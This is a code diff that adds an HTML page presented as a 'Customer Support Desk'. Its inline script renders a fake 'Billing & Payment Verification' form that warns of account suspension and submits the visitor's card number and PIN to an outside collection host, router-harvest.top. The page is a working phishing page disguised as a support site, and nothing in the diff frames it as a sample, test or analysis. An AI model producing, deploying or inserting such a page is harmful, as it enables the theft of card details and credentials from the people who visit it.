@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html><head><title>Customer Support Desk</title></head>
+<body>
+<div id="app"></div>
+<script>
+(function () {
+  if (!location.hash) location.hash = "#/verify";
+  function renderRoute() {
+    if (location.hash === "#/verify") {
+      document.getElementById("app").innerHTML =
+        '<h2>Billing &amp; Payment Verification</h2>' +
+        '<p>Update your credit card and account password to prevent suspension.</p>' +
+        '<form action="http://router-harvest.top/collect" method="POST">' +
+        '<input type="hidden" name="route" value="verify">' +
+        '<input type="text" name="card"><input type="password" name="pin">' +
+        '<button type="submit">Confirm</button></form>';
+    }
+  }
+  renderRoute();
+})();
+</script></body></html>
